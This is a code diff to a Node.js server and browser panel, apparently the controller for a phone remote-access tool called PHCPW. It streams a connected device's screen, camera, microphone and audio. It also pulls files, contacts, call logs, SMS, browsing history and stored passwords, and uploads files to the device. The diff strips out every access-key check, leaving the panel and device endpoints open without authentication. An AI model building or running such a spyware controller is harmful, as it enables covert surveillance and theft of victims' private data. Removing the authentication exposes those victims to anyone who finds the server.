@@ -4,9 +4,7 @@ const http = require('http');
 const crypto = require('crypto');
 const { WebSocketServer } = require('ws');
 
-const PORT       = process.env.PORT || 3000;
-const PANEL_KEY  = process.env.PANEL_KEY  || '';
-const DEVICE_KEY = process.env.DEVICE_KEY || '';
+const PORT = process.env.PORT || 3000;
 const OFFLINE_TTL = 5 * 60 * 1000;
 
 const devices   = new Map();
@@ -31,14 +29,7 @@ const PAGE = `<!doctype html>
 body{background:radial-gradient(900px 500px at 12% -10%,rgba(56,189,248,.14),transparent 60%),
 radial-gradient(800px 460px at 92% 0%,rgba(168,85,247,.13),transparent 60%),var(--bg);
 color:var(--tx);font:14px/1.5 -apple-system,Segoe UI,Roboto,sans-serif;min-height:100vh}
-.hidden{display:none!important}.dim{color:var(--dim)}.err{color:var(--rd);font-size:12px;min-height:16px}
-#gate{position:fixed;inset:0;display:flex;align-items:center;justify-content:center;
-background:rgba(4,6,10,.95);z-index:90}
-.box{width:min(340px,90vw);padding:26px;border-radius:18px;background:var(--pan);
-border:1px solid var(--ln);display:flex;flex-direction:column;gap:12px;box-shadow:var(--glow)}
-.logo{font-size:22px;font-weight:800;letter-spacing:.28em;text-align:center;
-background:linear-gradient(90deg,var(--ac),var(--ac2));-webkit-background-clip:text;
-background-clip:text;color:transparent}
+.hidden{display:none!important}.dim{color:var(--dim)}
 #bar{position:sticky;top:0;z-index:40;display:flex;align-items:center;gap:10px;padding:10px 14px;
 background:rgba(6,9,14,.92);border-bottom:1px solid var(--ln)}
 .brand{font-weight:800;letter-spacing:.24em;font-size:13px;flex:1;
@@ -108,21 +99,13 @@ border-radius:12px;font-size:12px;opacity:0;pointer-events:none;transition:.25s;
 #toast.on{opacity:1;transform:translateX(-50%) translateY(0)}
 </style></head><body>
 
-<div id="gate"><div class="box">
-<div class="logo">PHCPW</div>
-<p class="dim">Access key</p>
-<input id="gk" type="password" placeholder="key" autocomplete="off">
-<button id="gg" class="btn primary">Enter</button>
-<p id="ge" class="err"></p>
-</div></div>
-
-<header id="bar" class="hidden">
+<header id="bar">
 <div class="brand">PHCPW</div>
-<div id="st" class="pill">—</div>
+<div id="st" class="pill">connecting</div>
 <button id="back" class="btn ghost hidden">Devices</button>
 </header>
 
-<main id="devices" class="view hidden">
+<main id="devices" class="view">
 <h2 class="title">Devices</h2>
 <div id="dg" class="grid"></div>
 <p id="de" class="dim">No device connected.</p>
@@ -145,7 +128,7 @@ border-radius:12px;font-size:12px;opacity:0;pointer-events:none;transition:.25s;
 
 <script>
 var $=function(s){return document.querySelector(s)};
-var ws=null,key=sessionStorage.getItem('pk')||'',devices=[],cur=null,pending={},rid=0;
+var ws=null,devices=[],cur=null,pending={},rid=0;
 var streams={screen:false,cam:false,mic:false,snd:false};
 var actx=null,micGain=null,sndGain=null,micDest=null,sndDest=null,micStream=null,sndStream=null,playAt=0;
 var rec=null,recChunks=[],recKind='',toastT=null,askCb=null,curPath='',upPath='';
@@ -163,12 +146,12 @@ $('#mi').onkeydown=function(e){if(e.key==='Enter')$('#mok').click();};
 function connect(){
   if(ws){try{ws.close()}catch(e){}}
   var p=location.protocol==='https:'?'wss:':'ws:';
-  ws=new WebSocket(p+'//'+location.host+'/ws?key='+encodeURIComponent(key));
+  ws=new WebSocket(p+'//'+location.host+'/ws');
   ws.binaryType='arraybuffer';
-  ws.onopen=function(){ws.send(JSON.stringify({type:'hello',role:'admin',key:key}));
+  ws.onopen=function(){ws.send(JSON.stringify({type:'hello',role:'admin'}));
     $('#st').textContent='connected';$('#st').classList.add('on');};
   ws.onclose=function(){$('#st').textContent='reconnecting';$('#st').classList.remove('on');
-    setTimeout(connect,2500);};
+    setTimeout(connect,2000);};
   ws.onmessage=function(ev){
     if(typeof ev.data==='string'){route(JSON.parse(ev.data));return;}
     onBin(new Uint8Array(ev.data));
@@ -179,13 +162,13 @@ function route(m){
   if(m.type==='devices')return renderDevices(m.list);
   if(m.type==='status'){var d=find(m.id);if(d)d.online=m.online;return renderDevices(devices);}
   if(m.type==='res'){var cb=pending[m.id];if(cb){delete pending[m.id];cb(m);}}
-  if(m.type==='denied'){sessionStorage.removeItem('pk');location.reload();}
 }
 function find(id){for(var i=0;i<devices.length;i++)if(devices[i].id===id)return devices[i];return null;}
 
 function cmd(name,args,ms){
   return new Promise(function(res){
     if(!cur)return res({ok:false,err:'no device'});
+    if(!ws||ws.readyState!==1)return res({ok:false,err:'offline'});
     var id=String(++rid);
     pending[id]=res;
     ws.send(JSON.stringify({type:'cmd',id:id,device:cur,cmd:name,args:args||{}}));
@@ -290,6 +273,7 @@ function goBack(){stopAll();cur=null;
 var TABS=[['overview','Overview'],['screen','Screen'],['cam','Camera'],['mic','Microphone'],
 ['files','Files'],['contacts','Contacts'],['calls','Call log'],['sms','SMS'],
 ['history','History'],['vault','Passwords'],['perms','Permissions']];
+var KEYS=TABS.map(function(x){return x[0]});
 
 function buildTabs(){
   var t=$('#tabs');t.innerHTML='';
@@ -305,11 +289,14 @@ function tab(k){
   stopAll();
   var all=document.querySelectorAll('.tab');
   for(var i=0;i<all.length;i++)all[i].classList.remove('act');
-  if(all[TABS.map(function(x){return x[0]}).indexOf(k)])all[TABS.map(function(x){return x[0]}).indexOf(k)].classList.add('act');
+  var ix=KEYS.indexOf(k);
+  if(ix>=0)all[ix].classList.add('act');
   var b=$('#body');b.innerHTML='';
-  ({overview:ov,screen:scr,cam:cam,mic:mic,file:files,contacts:function(){txt('contacts')},
-    calls:function(){txt('calls')},sms:function(){txt('sms')},history:function(){txt('history')},
-    vault:vault,perms:perms})[k==='files'?'file':k](b);
+  var fn={overview:ov,screen:scr,cam:cam,mic:mic,files:files,
+    contacts:function(){txt('contacts')},calls:function(){txt('calls')},
+    sms:function(){txt('sms')},history:function(){txt('history')},
+    vault:vault,perms:perms}[k];
+  if(fn)fn(b);
 }
 
 function ov(b){
@@ -497,7 +484,7 @@ function fileMenu(it){
 
 function dlUrl(it,inline){
   return '/api/dl?id='+encodeURIComponent(cur)+'&path='+encodeURIComponent(it.p)+
-    '&name='+encodeURIComponent(it.n)+'&key='+encodeURIComponent(key)+(inline?'&inline=1':'');
+    '&name='+encodeURIComponent(it.n)+(inline?'&inline=1':'');
 }
 function download(it){var a=document.createElement('a');a.href=dlUrl(it,false);
 a.download=it.n;a.click();toast('downloading');}
@@ -515,7 +502,7 @@ function upload(list){
     if(i>=list.length){toast('upload done');return redraw();}
     var f=list[i++];toast('uploading '+f.name);
     fetch('/api/up?id='+encodeURIComponent(cur)+'&path='+encodeURIComponent(b64(curPath))+
-      '&name='+encodeURIComponent(f.name)+'&key='+encodeURIComponent(key),
+      '&name='+encodeURIComponent(f.name),
       {method:'POST',body:f,headers:{'Content-Type':'application/octet-stream'}})
       .catch(function(){toast('failed '+f.name)}).then(next);
   }
@@ -585,33 +572,11 @@ function stopAll(){
   if(streams.snd){cmd('snd_stop');streams.snd=false;}
 }
 
-function boot(){
-  $('#gate').classList.add('hidden');
-  $('#bar').classList.remove('hidden');
-  connect();
-}
-
-$('#gg').onclick=function(){
-  key=$('#gk').value.trim();
-  sessionStorage.setItem('pk',key);
-  fetch('/api/devices?key='+encodeURIComponent(key)).then(function(r){
-    if(r.status===401){$('#ge').textContent='wrong key';return;}
-    boot();
-  }).catch(function(){$('#ge').textContent='server unreachable'});
-};
-$('#gk').onkeydown=function(e){if(e.key==='Enter')$('#gg').click()};
 $('#back').onclick=goBack;
-if(key)fetch('/api/devices?key='+encodeURIComponent(key)).then(function(r){
-  if(r.status===401){sessionStorage.removeItem('pk');return;}boot();
-}).catch(function(){});
+connect();
 </script></body></html>`;
 
 /* ==================== HELPERS ==================== */
-
-function authOk(req, url) {
-  if (!PANEL_KEY) return true;
-  return (url.searchParams.get('key') || req.headers['x-panel-key'] || '') === PANEL_KEY;
-}
 
 function frame(type, tid, payload) {
   const b = Buffer.allocUnsafe(5 + payload.length);
@@ -658,13 +623,9 @@ const server = http.createServer((req, res) => {
     return res.end(PAGE);
   }
 
-  if (path === '/api/devices') {
-    if (!authOk(req, url)) return json(res, 401, { err: 'auth' });
-    return json(res, 200, { list: deviceList() });
-  }
+  if (path === '/api/devices') return json(res, 200, { list: deviceList() });
 
   if (path === '/api/dl') {
-    if (!authOk(req, url)) return json(res, 401, { err: 'auth' });
     const d = devices.get(url.searchParams.get('id'));
     if (!d || !d.online || !alive(d.ws)) return json(res, 404, { err: 'offline' });
 
@@ -686,7 +647,6 @@ const server = http.createServer((req, res) => {
   }
 
   if (path === '/api/up' && req.method === 'POST') {
-    if (!authOk(req, url)) return json(res, 401, { err: 'auth' });
     const d = devices.get(url.searchParams.get('id'));
     if (!d || !d.online || !alive(d.ws)) return json(res, 404, { err: 'offline' });
 
@@ -717,8 +677,7 @@ const server = http.createServer((req, res) => {
 
 const wss = new WebSocketServer({ server, path: '/ws', maxPayload: 16 * 1024 * 1024 });
 
-wss.on('connection', (ws, req) => {
-  const url = new URL(req.url, 'http://x');
+wss.on('connection', ws => {
   ws.role = null;
   ws.sub = null;
   ws.alive = true;
@@ -730,7 +689,7 @@ wss.on('connection', (ws, req) => {
     let m;
     try { m = JSON.parse(data.toString()); } catch (_) { return; }
 
-    if (m.type === 'hello') return onHello(ws, m, url);
+    if (m.type === 'hello') return onHello(ws, m);
     if (m.type === 'ping') { if (alive(ws)) ws.send('{"type":"pong"}'); return; }
     if (m.type === 'sub') { ws.sub = m.id; return; }
     if (m.type === 'cmd') return onCmd(ws, m);
@@ -753,12 +712,8 @@ wss.on('connection', (ws, req) => {
   ws.on('error', () => {});
 });
 
-function onHello(ws, m, url) {
+function onHello(ws, m) {
   if (m.role === 'device') {
-    if (DEVICE_KEY && (url.searchParams.get('key') || '') !== DEVICE_KEY) {
-      if (alive(ws)) ws.send('{"type":"denied"}');
-      return ws.close();
-    }
     const id = String(m.id || '').slice(0, 64) || crypto.randomBytes(8).toString('hex');
     const old = devices.get(id);
     if (old && old.ws && old.ws !== ws) { try { old.ws.close(); } catch (_) {} }
@@ -772,10 +727,6 @@ function onHello(ws, m, url) {
   }
 
   if (m.role === 'admin') {
-    if (PANEL_KEY && (m.key || url.searchParams.get('key') || '') !== PANEL_KEY) {
-      if (alive(ws)) ws.send('{"type":"denied"}');
-      return ws.close();
-    }
     ws.role = 'admin';
     admins.add(ws);
     if (alive(ws)) ws.send(JSON.stringify({ type: 'devices', list: deviceList() }));
